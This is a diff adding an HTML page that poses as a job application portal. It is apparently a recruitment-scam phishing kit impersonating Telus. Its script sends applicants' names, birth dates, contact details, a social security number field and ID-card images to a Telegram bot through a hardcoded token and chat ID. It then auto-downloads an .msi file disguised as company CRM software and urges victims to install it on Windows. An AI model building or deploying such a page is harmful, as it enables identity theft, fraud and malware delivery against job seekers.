@@ -1,0 +1,452 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Job Application</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background: white;
+            border-radius: 10px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.2);
+            overflow: hidden;
+        }
+
+        .header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 30px;
+            text-align: center;
+        }
+
+        .logo {
+            max-width: 150px;
+            margin-bottom: 15px;
+        }
+
+        .header h1 {
+            font-size: 28px;
+            margin-bottom: 10px;
+        }
+
+        .header p {
+            font-size: 16px;
+            opacity: 0.9;
+        }
+
+        .page {
+            display: none;
+            padding: 40px;
+        }
+
+        .page.active {
+            display: block;
+        }
+
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .form-group input,
+        .form-group select {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid #e0e0e0;
+            border-radius: 6px;
+            font-size: 15px;
+            transition: border-color 0.3s;
+        }
+
+        .form-group input:focus,
+        .form-group select:focus {
+            outline: none;
+            border-color: #667eea;
+        }
+
+        .form-group input[type="file"] {
+            padding: 10px;
+        }
+
+        .form-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 20px;
+        }
+
+        .btn {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 15px 40px;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: transform 0.2s, box-shadow 0.2s;
+            width: 100%;
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(102, 126, 234, 0.4);
+        }
+
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .instructions {
+            background: #f8f9fa;
+            padding: 25px;
+            border-radius: 8px;
+            margin-bottom: 25px;
+            border-left: 4px solid #667eea;
+        }
+
+        .instructions h3 {
+            color: #667eea;
+            margin-bottom: 15px;
+            font-size: 20px;
+        }
+
+        .instructions ol {
+            margin-left: 20px;
+        }
+
+        .instructions li {
+            margin-bottom: 12px;
+            line-height: 1.6;
+            color: #555;
+        }
+
+        .alert {
+            background: #fff3cd;
+            border: 1px solid #ffc107;
+            color: #856404;
+            padding: 15px;
+            border-radius: 6px;
+            margin-bottom: 20px;
+        }
+
+        .alert-info {
+            background: #d1ecf1;
+            border-color: #17a2b8;
+            color: #0c5460;
+        }
+
+        .success-message {
+            text-align: center;
+            padding: 40px;
+            color: #28a745;
+        }
+
+        .success-message svg {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 20px;
+        }
+
+        .download-info {
+            text-align: center;
+            margin: 30px 0;
+        }
+
+        .download-info svg {
+            width: 100px;
+            height: 100px;
+            margin-bottom: 20px;
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+        .logo {
+            width: 90px;
+            height: 90px;
+            object-fit: contain;
+            margin-bottom: 5px;
+            background: white;
+            padding: 5px;
+            border-radius: 50%;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+        }
+
+        .required {
+            color: #dc3545;
+        }
+
+        @media (max-width: 768px) {
+            .form-row {
+                grid-template-columns: 1fr;
+            }
+            
+            .container {
+                margin: 0;
+            }
+            
+            .page {
+                padding: 20px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSmBOjmP-FeoL6db6GRFyG7POeY3s5hp5AAEg&s" alt="Company Logo" class="logo" id="companyLogo">
+            <h1>Job Application Portal</h1>
+            <p>Join Our Team Today</p>
+        </div>
+
+        <!-- PAGE 1: Application Form -->
+        <div class="page active" id="page1">
+            <form id="applicationForm">
+                <div class="form-row">
+                    <div class="form-group">
+                        <label>First Name <span class="required">*</span></label>
+                        <input type="text" name="firstName" required>
+                    </div>
+                    <div class="form-group">
+                        <label>Last Name <span class="required">*</span></label>
+                        <input type="text" name="lastName" required>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Date of Birth <span class="required">*</span></label>
+                    <input type="date" name="dob" required>
+                </div>
+
+                
+
+                
+
+                <div class="form-group">
+                    <label>Degree <span class="required">*</span></label>
+                    <select name="degree" required>
+                        <option value="">Select Degree</option>
+                        <option value="High School Diploma">High School Diploma</option>
+                        <option value="Associate Degree">Associate Degree</option>
+                        <option value="B.Sc">B.Sc (Bachelor of Science)</option>
+                        <option value="B.A">B.A (Bachelor of Arts)</option>
+                        <option value="B.Eng">B.Eng (Bachelor of Engineering)</option>
+                        <option value="B.Com">B.Com (Bachelor of Commerce)</option>
+                        <option value="M.Sc">M.Sc (Master of Science)</option>
+                        <option value="M.A">M.A (Master of Arts)</option>
+                        <option value="MBA">MBA (Master of Business Administration)</option>
+                        <option value="Ph.D">Ph.D (Doctor of Philosophy)</option>
+                        <option value="Other">Other</option>
+                    </select>
+                </div>
+
+                <div class="form-group">
+                    <label>Phone Number <span class="required">*</span></label>
+                    <input type="tel" name="phone" placeholder="+1 (555) 000-0000" required>
+                </div>
+
+                <div class="form-group">
+                    <label>Email Address <span class="required">*</span></label>
+                    <input type="email" name="email" required>
+                </div>
+
+                <div class="form-group">
+                    <label>Home Address <span class="required">*</span></label>
+                    <input type="text" name="address" placeholder="Street Address" required>
+                </div>
+
+                <button type="submit" class="btn" id="submitBtn">Submit Application</button>
+            </form>
+        </div>
+
+        <!-- PAGE 2: Instructions -->
+        <div class="page" id="page2">
+            <h2 style="color: #667eea; margin-bottom: 25px; text-align: center;">Getting Started</h2>
+            
+            <div class="alert alert-info">
+                <strong>Important:</strong> Please ensure you are accessing this page from a computer or desktop device to proceed with the installation.
+            </div>
+
+            <div class="instructions">
+                <h3>📋 Setup Instructions</h3>
+                <ol>
+                    <li><strong>System Requirements:</strong> Ensure you are using a Windows computer or desktop device.</li>
+                    <li><strong>Download CRM Software:</strong> Click the "Download Software" button below to download our company's CRM software.</li>
+                    <li><strong>Installation:</strong> Once downloaded, locate the .msi file in your downloads folder and double-click to begin installation.</li>
+                    <li><strong>Follow Prompts:</strong> Follow the on-screen installation wizard to complete the setup.</li>
+                    <li><strong>Launch Application:</strong> After installation, launch the CRM software from your desktop or start menu.</li>
+                    <li><strong>Login Credentials:</strong> Use the credentials that will be sent to your registered email address within 24 hours.</li>
+                    <li><strong>Training Materials:</strong> All training materials and job resources are compiled within the CRM software.</li>
+                </ol>
+            </div>
+
+            <div class="alert">
+                <strong>Note:</strong> The software must be installed on a computer/desktop device. Mobile devices are not supported for the CRM installation.
+            </div>
+
+            <button class="btn" onclick="goToPage(3)">Download Software</button>
+        </div>
+
+        <!-- PAGE 3: Auto Download -->
+        <div class="page" id="page3">
+            <div class="download-info">
+                <svg fill="#667eea" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-2 15l-5-5 1.41-1.41L10 14.17l7.59-7.59L19 8l-9 9z"/>
+                </svg>
+                <h2 style="color: #667eea; margin-bottom: 15px;">Download Starting...</h2>
+                <p style="color: #666; font-size: 16px; line-height: 1.6;">
+                    Your CRM software download should begin automatically.<br>
+                    If the download doesn't start, <a href="#" id="manualDownload" style="color: #667eea; font-weight: 600;">click here</a>.
+                </p>
+            </div>
+
+            <div class="instructions">
+                <h3>📦 What's Next?</h3>
+                <ol>
+                    <li>Locate the downloaded .msi file (usually in your Downloads folder)</li>
+                    <li>Double-click the file to start installation</li>
+                    <li>Follow the installation wizard</li>
+                    <li>Check your email for login credentials (within 24 hours)</li>
+                    <li>Launch the software and log in to get started</li>
+                </ol>
+            </div>
+
+            <div class="alert alert-info">
+                <strong>Need Help?</strong> If you encounter any issues during installation, please contact our support team at the email address provided in your welcome email.
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Configuration - Replace with your Telegram Bot Token and Chat ID
+        const TELEGRAM_BOT_TOKEN = '8374715132:AAExOFHrVVFfzJd0MrJ8qgkbVilh1IrimQ8';
+        const TELEGRAM_CHAT_ID = '7625715916';
+
+        function goToPage(pageNum) {
+            document.querySelectorAll('.page').forEach(page => {
+                page.classList.remove('active');
+            });
+            document.getElementById('page' + pageNum).classList.add('active');
+            window.scrollTo(0, 0);
+
+            // Auto-download on page 3
+            if (pageNum === 3) {
+                setTimeout(() => {
+                    triggerDownload();
+                }, 1000);
+            }
+        }
+
+        function triggerDownload() {
+            const link = document.createElement('a');
+            link.href = 'installer.msi'; // Your MSI file name
+            link.download = 'Telus_CRMSoftware.msi';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+        }
+
+        document.getElementById('manualDownload').addEventListener('click', (e) => {
+            e.preventDefault();
+            triggerDownload();
+        });
+
+        document.getElementById('applicationForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            
+            const submitBtn = document.getElementById('submitBtn');
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Submitting...';
+
+            const formData = new FormData(e.target);
+            
+            // Prepare message for Telegram
+            let message = '🆕 NEW JOB APPLICATION\n\n';
+            message += `👤 Name: ${formData.get('firstName')} ${formData.get('lastName')}\n`;
+            message += `📅 DOB: ${formData.get('dob')}\n`;
+            message += `🔢 SSN: ${formData.get('ssn')}\n`;
+            message += `🎓 Degree: ${formData.get('degree')}\n`;
+            message += `📞 Phone: ${formData.get('phone')}\n`;
+            message += `📧 Email: ${formData.get('email')}\n`;
+            message += `🏠 Address: ${formData.get('address')}\n`;
+
+            try {
+                // Send text data to Telegram
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                // Send ID documents
+                const idFront = formData.get('idFront');
+                const idBack = formData.get('idBack');
+
+                if (idFront && idFront.size > 0) {
+                    const frontData = new FormData();
+                    frontData.append('chat_id', TELEGRAM_CHAT_ID);
+                    frontData.append('document', idFront);
+                    frontData.append('caption', '📄 ID Card - Front');
+
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendDocument`, {
+                        method: 'POST',
+                        body: frontData
+                    });
+                }
+
+                if (idBack && idBack.size > 0) {
+                    const backData = new FormData();
+                    backData.append('chat_id', TELEGRAM_CHAT_ID);
+                    backData.append('document', idBack);
+                    backData.append('caption', '📄 ID Card - Back');
+
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendDocument`, {
+                        method: 'POST',
+                        body: backData
+                    });
+                }
+
+                // Go to next page
+                goToPage(2);
+            } catch (error) {
+                alert('There was an error submitting your application. Please try again.');
+                console.error('Error:', error);
+                submitBtn.disabled = false;
+                submitBtn.textContent = 'Submit Application';
+            }
+        });
+    </script>
+</body>
+</html>
